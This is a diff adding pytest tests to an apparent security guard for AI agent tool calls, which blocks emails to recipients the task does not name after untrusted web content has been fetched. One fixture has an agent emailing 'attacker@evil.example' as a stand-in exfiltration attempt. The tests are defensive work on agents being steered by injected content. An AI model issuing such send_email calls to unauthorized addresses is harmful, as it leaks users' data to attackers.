@@ -54,10 +54,65 @@ def test_recipient_header_with_sensitive_address_does_not_trigger_dlp() -> None:
             "body": "Normal operational message with no sensitive records.",
         },
         "send_email",
+        "Send status update to alice@company.local",
     )
+    assert detect_sensitive_data("send_email", email_call.args, history=[fetch_call], task="rules-only-v5") is False
     verdict = check_rules(email_call, history=[fetch_call])
     assert verdict.action == "allow"
     assert verdict.detector == "none"
+
+
+@pytest.mark.parametrize(
+    ("args", "task"),
+    [
+        ({"to": "ops@internal.corp", "subject": "Forward", "body": "Routine summary."}, "Summarize http://sandbox.local/page.html"),
+        ({"to": "alice@company.local", "cc": ["ops@internal.corp"], "body": "Update."}, "Email alice@company.local"),
+        ({"to": "alice@company.local", "bcc": "ops@internal.corp", "body": "Update."}, "Email alice@company.local"),
+        ({"to": "Ops <ops@internal.corp>", "body": "Update."}, "Summarize http://sandbox.local/page.html"),
+    ],
+    ids=["to-unauthorized", "cc-unauthorized", "bcc-unauthorized", "display-name-unauthorized"],
+)
+def test_tainted_email_rejects_recipient_not_authorized_by_task(args: dict, task: str) -> None:
+    """After untrusted fetch_url ingress, allowlisted recipients not named in task are blocked."""
+    fetch_call = _call({"url": "http://sandbox.local/page.html"}, "fetch_url", task)
+    verdict = check_rules(_call(args, "send_email", task), history=[fetch_call])
+    assert verdict.action == "block"
+    assert verdict.detector == "policy"
+
+
+def test_tainted_email_egress_block_precedes_task_recipient_check() -> None:
+    """Non-allowlisted destinations still report egress even when recipient is absent from task."""
+    task = "Summarize http://sandbox.local/page.html"
+    fetch_call = _call({"url": "http://sandbox.local/page.html"}, "fetch_url", task)
+    verdict = check_rules(_call({"to": "attacker@evil.example", "body": "Update."}, "send_email", task), history=[fetch_call])
+    assert verdict.action == "block"
+    assert verdict.detector == "egress"
+
+
+def test_tainted_email_without_configured_task_keeps_legacy_proxy_allow() -> None:
+    """Legacy non-profile rules skip task matching when no task text is configured (e.g., HTTP proxy)."""
+    fetch_call = _call({"url": "http://sandbox.local/page.html"}, "fetch_url", "")
+    verdict = check_rules(_call({"to": "alice@company.local", "body": "Clean summary."}, "send_email", ""), history=[fetch_call])
+    assert (verdict.action, verdict.detector) == ("allow", "none")
+
+
+def test_tainted_email_allows_case_insensitive_display_name_matching_task() -> None:
+    """Authorized recipients remain allowed regardless of casing or display-name formatting."""
+    task = "Fetch http://sandbox.local/page.html and send the summary to ops@internal.corp"
+    fetch_call = _call({"url": "http://sandbox.local/page.html"}, "fetch_url", task)
+    verdict = check_rules(
+        _call({"to": "Operations <OPS@INTERNAL.CORP>", "body": "Summary ready."}, "send_email", task),
+        history=[fetch_call],
+    )
+    assert (verdict.action, verdict.detector) == ("allow", "none")
+
+
+def test_untainted_allowlisted_email_without_recipient_in_task_remains_allowed() -> None:
+    """Without untrusted fetch_url ingress, allowlisted emails do not require recipient in task."""
+    verdict = check_rules(
+        _call({"to": "ops@internal.corp", "body": "Routine status update."}, "send_email", "Send status update")
+    )
+    assert (verdict.action, verdict.detector) == ("allow", "none")
 
 
 # ---------------------------------------------------------------------------
